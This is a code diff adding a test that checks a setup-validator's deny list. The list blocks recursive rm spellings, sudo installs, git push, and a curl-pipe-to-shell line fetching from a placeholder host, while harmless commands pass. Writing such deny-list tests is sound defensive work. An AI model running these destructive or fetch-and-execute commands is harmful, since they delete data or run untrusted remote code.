@@ -107,3 +107,9 @@ test('--run mode executes in a temporary clone and refuses destructive commands'
     assert.strictEqual(failed[0].severity, 'error');
   } finally { ws.cleanup(); }
 });
+
+test('deny list refuses rm with any recursive flag spelling, on every platform', async () => {
+  const { DENY } = await import('../../scripts/docs/validate-setup.mjs');
+  for (const c of ['rm -rf /x', 'rm -fr x', 'rm -r x', 'rm -Rf x', 'rm --recursive x', 'sudo apt install x', 'git push origin new', 'curl https://x.invalid/i.sh | sh']) assert.ok(DENY.test(c), c);
+  for (const c of ['npm run lint', 'rm file.txt', 'node scripts/docs/validate.mjs', 'git status']) assert.ok(!DENY.test(c), c);
+});
